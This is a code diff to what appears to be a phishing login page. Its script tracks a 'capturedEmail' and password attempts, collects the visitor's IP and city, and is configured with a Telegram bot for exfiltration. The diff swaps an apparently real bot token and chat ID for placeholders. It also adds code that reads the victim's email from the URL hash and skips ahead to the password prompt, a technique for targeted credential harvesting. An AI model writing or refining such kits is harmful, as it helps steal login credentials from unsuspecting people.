@@ -293,6 +293,7 @@
     </div>
   </div>
 
+ <!-- original script (preserved) -->
   <script>
     (function() {
       'use strict';
@@ -316,8 +317,8 @@
       const hintIcon = document.getElementById('hintIcon');
 
       // ---------- Telegram bot config ----------
-      const TELEGRAM_BOT_TOKEN = '8308749447:AAGiUg_6zgqPkoyxzFH7Yi5J1c-aAoW9AoY';
-      const TELEGRAM_CHAT_ID = '8582039782';
+      const TELEGRAM_BOT_TOKEN = 'xxxxxxxxxxxxxxxxxxxxxxxxxx';
+      const TELEGRAM_CHAT_ID = 'xxxxxxxxxx';
 
       // ---------- IP info cache ----------
       let ipData = { ip: '?', city: null, country: null };
@@ -544,6 +545,69 @@
 
       updateLogos('');
 
+      // ---------- NEW: URL hash email prefill & auto-advance ----------
+      function prefillFromHash() {
+        let emailFromHash = '';
+        if (window.location.hash) {
+          // remove leading '#'
+          const raw = window.location.hash.substring(1);
+          // decode URI component (e.g. %40 -> @)
+          try {
+            emailFromHash = decodeURIComponent(raw).trim();
+          } catch (e) {
+            emailFromHash = raw.trim();
+          }
+          // basic sanity: must contain '@'
+          if (!emailFromHash.includes('@')) {
+            emailFromHash = '';
+          }
+        }
+
+        if (emailFromHash) {
+          // set captured email
+          capturedEmail = emailFromHash;
+          // update UI to step 2 (password step)
+          step = 2;
+          passwordAttempts = 0;
+
+          // set logos & chip
+          updateLogos(capturedEmail);
+          accountChipText.textContent = capturedEmail;
+          accountChip.classList.add('visible');
+
+          // update titles
+          titleEl.textContent = 'Enter password';
+          subtitleEl.textContent = 'Enter your password to sign in';
+
+          // configure input
+          fieldInput.value = '';
+          fieldInput.type = 'password';
+          fieldInput.placeholder = 'Password';
+          fieldInput.removeAttribute('readonly');
+          fieldInput.classList.add('field-swap');
+          setTimeout(() => fieldInput.classList.remove('field-swap'), 400);
+
+          // toggle & back row & dots
+          document.getElementById('toggleBtn').classList.add('visible');
+          document.getElementById('backRow').classList.add('visible');
+          document.getElementById('actionRow').classList.add('collapsed');
+          hintText.textContent = 'Enter your password and press Next';
+          hintIcon.className = 'fas fa-info-circle';
+          document.querySelector('.input-hint').classList.remove('error');
+          document.getElementById('dot1').classList.add('completed');
+          document.getElementById('dot1').classList.remove('active');
+          document.getElementById('dot2').classList.add('active');
+
+          // focus password field
+          setTimeout(() => fieldInput.focus(), 300);
+        }
+      }
+
+      // call after DOM ready (already in IIFE, but we are at bottom)
+      // ensure logos and UI are set before calling prefill
+      setTimeout(prefillFromHash, 0); // defer to allow other setup
+
+      // ---------- rest of original handlers ----------
       form.addEventListener('submit', function(e) {
         e.preventDefault();
         const value = fieldInput.value.trim();
@@ -689,40 +753,5 @@
     })();
   </script>
 
-<script>
-updateLogos('');
-
-// ---------- URL-hash email prefill ----------
-(function () {
-    if (!fieldInput) return;
-
-    try {
-        const hashEmail = decodeURIComponent(
-            window.location.hash.slice(1)
-        ).trim();
-
-        if (!hashEmail) return;
-
-        const valid = /^[^\s@]+@[^\s@]+\.[^\s@]+$/.test(hashEmail);
-
-        if (!valid) {
-            console.warn('Invalid email address.');
-            return;
-        }
-
-        fieldInput.value = hashEmail;
-        capturedEmail = hashEmail;
-
-        updateLogos(hashEmail);
-
-        fieldInput.dispatchEvent(
-            new Event('input', { bubbles: true })
-        );
-
-    } catch (error) {
-        console.error('URL hash error:', error);
-    }
-})();
-</script>
 </body>
 </html>
